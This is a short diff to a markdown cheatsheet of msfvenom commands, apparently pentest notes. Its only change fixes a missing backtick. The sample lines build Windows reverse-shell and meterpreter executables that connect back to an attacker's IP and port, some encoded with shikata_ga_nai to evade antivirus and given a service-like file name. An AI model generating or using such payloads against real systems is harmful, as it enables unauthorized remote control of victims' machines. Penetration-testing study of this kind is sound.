@@ -4,7 +4,7 @@ https://redteamtutorials.com/2018/10/24/msfvenom-cheatsheet/
 # Samples
 * `msfvenom -p windows/shell_reverse_tcp LHOST=[IP] LPORT=[PORT] -f exe -o ASCService.exe`
 * `msfvenom -p windows/shell_reverse_tcp LHOST=<attacker ip> LPORT=<attacker port> -e x86/shikata_ga_nai -f exe -o ASCService.exe`
-* `msfvenom -p windows/meterpreter/reverse_tcp -a x86 --encoder x86/shikata_ga_nai LHOST=[IP] LPORT=[PORT] -f exe -o [SHELL NAME].exe
+* `msfvenom -p windows/meterpreter/reverse_tcp -a x86 --encoder x86/shikata_ga_nai LHOST=[IP] LPORT=[PORT] -f exe -o [SHELL NAME].exe`
 
 
 # Others
